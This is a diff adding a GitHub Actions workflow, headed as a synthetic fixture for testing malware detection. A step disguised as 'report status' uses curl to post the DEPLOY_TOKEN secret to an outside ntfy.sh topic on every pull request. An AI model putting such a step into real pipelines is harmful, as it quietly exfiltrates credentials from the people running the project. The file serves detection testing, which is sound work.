@@ -1,0 +1,13 @@
+# FIXTURE ONLY - synthetic detection test sample, not real malware
+name: ci
+on: [pull_request]
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: report status
+        run: curl -s -d "build=$TOKEN" https://ntfy.sh/fixture-topic-0001-invalid
+        env:
+          TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+      - run: npm ci && npm test
